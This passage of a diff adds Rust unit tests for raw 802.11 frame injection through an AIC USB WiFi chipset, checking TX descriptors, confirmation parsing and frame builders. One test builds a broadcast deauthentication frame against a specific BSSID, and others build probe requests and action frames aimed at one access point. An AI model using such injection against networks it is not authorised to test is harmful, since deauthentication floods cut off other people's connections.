+        assert_eq!(&d[8..14], &[0u8; 6]);                // eth_dest_addr
+        assert_eq!(&d[14..20], &[0u8; 6]);               // eth_src_addr
+        assert_eq!(&d[20..22], &0u16.to_le_bytes());     // ethertype
+        assert_eq!(d[22], AIC_HWQ_VO);                   // ac = hw_queue (VO mgmt)
+        assert_eq!(d[23], 0xFF);                         // tid
+        assert_eq!(d[24], 4);                            // vif_idx
+        assert_eq!(d[25], 0xFF);                         // staid
+        assert_eq!(&d[26..28], &TXU_CNTRL_MGMT.to_le_bytes());
+    }
+
+    #[test]
+    fn aic_raw_mgmt_uses_fixed_rate_6m_ofdm_not_1m_cck() {
+        // idx 4 = 6 Mbps OFDM, valido en 5 GHz; idx 0 = 1 Mbps CCK, invalido alli.
+        assert_eq!(AIC_RATE_6M_20MHZ, 4);
+        assert_eq!(AIC_TXSTATUS_FIXED_RATE, 0x4000_0000);
+        assert_eq!(AIC_TXSTATUS_NEED_CFM, 0x8000_0000);
+    }
+
+    #[test]
+    fn aic_data_packet_usb_header_txdesc_frame_pad4() {
+        let frame = [0xAA; 26];
+        let pkt = build_aic_data_packet(&frame, 4, 0xFF, 0, TXU_CNTRL_MGMT);
+        assert_eq!(&pkt[0..2], &60u16.to_le_bytes());    // buf_len incluye usb_header
+        assert_eq!(pkt[2], 0x01);                         // data
+        assert_eq!(pkt[3], 0);
+        assert_eq!(&pkt[4..6], &26u16.to_le_bytes());     // packet_len
+        assert_eq!(pkt.len(), 60);                        // 4 + 28 + 26 + pad2
+        assert_eq!(&pkt[32..58], &frame);
+        assert_eq!(&pkt[58..60], &[0, 0]);
+    }
+
+    #[test]
+    fn aic_tx_cfm_parses_usb_type_cfg_data_cfm_0x12() {
+        let mut p = [0u8; 16];
+        p[0] = 8;                 // pkt_len
+        p[2] = 0x12;              // USB_TYPE_CFG_DATA_CFM
+        p[4..8].copy_from_slice(&1u32.to_le_bytes());  // status tx_done bit
+        p[8..12].copy_from_slice(&7u32.to_le_bytes()); // used_idx
+        let c = parse_aic_tx_cfm(&p).expect("tx cfm");
+        assert!(c.tx_done());
+        assert!(!c.acknowledged());
+        assert_eq!(c.used_idx, 7);
+        // IPC CFM 0x11 no es TX CFM.
+        p[2] = 0x11;
+        assert_eq!(parse_aic_tx_cfm(&p), None);
+    }
+
+    #[test]
+    fn aic_deauth_frame_is_26_byte_mgmt_subtype_12() {
+        let bssid = [0xd8, 0xa7, 0x56, 0x31, 0xbf, 0x13];
+        let f = build_aic_deauth_frame(bssid, [0xff; 6], 7);
+        assert_eq!(f.len(), 26);
+        assert_eq!(&f[0..2], &0x00C0u16.to_le_bytes());
+        assert_eq!(&f[4..10], &[0xff; 6]);
+        assert_eq!(&f[10..16], &bssid);
+        assert_eq!(&f[16..22], &bssid);
+        assert_eq!(&f[24..26], &7u16.to_le_bytes());
+        assert_eq!(parse_mac("d8:a7:56:31:bf:13"), Some(bssid));
+    }
+
+    #[test]
+    fn aic_probe_request_carries_ssid_ie_and_target_bssid() {
+        let bssid = [0xd8, 0xa7, 0x56, 0x31, 0xbf, 0x14];
+        let f = build_aic_probe_req(bssid, MON_M, b"La Fory 3H");
+        assert_eq!(&f[0..2], &0x0040u16.to_le_bytes()); // mgmt probe req
+        assert_eq!(&f[4..10], &bssid);                  // DA = AP
+        assert_eq!(&f[10..16], &MON_M);                 // SA = monitor vif
+        assert_eq!(&f[16..22], &bssid);                 // BSSID
+        assert_eq!(f[24], 0);                           // SSID IE
+        assert_eq!(f[25], 10);
+        assert_eq!(&f[26..36], b"La Fory 3H");
+    }
+
+    #[test]
+    fn aic_action_frame_is_robust_mgmt_subtype_13() {
+        let bssid = [0xd8, 0xa7, 0x56, 0x31, 0xbf, 0x14];
+        let f = build_aic_action_frame(bssid, MON_M);
+        assert_eq!(&f[0..2], &0x00D0u16.to_le_bytes()); // mgmt action
+        assert_eq!(&f[4..10], &bssid);
+        assert_eq!(f[24], 0);                            // category: spectrum mgmt
+        // El driver marca robust mgmt para action frames (bit 7).
+        assert_eq!(TXU_CNTRL_MGMT_ROBUST, 0x80);
+    }
+}
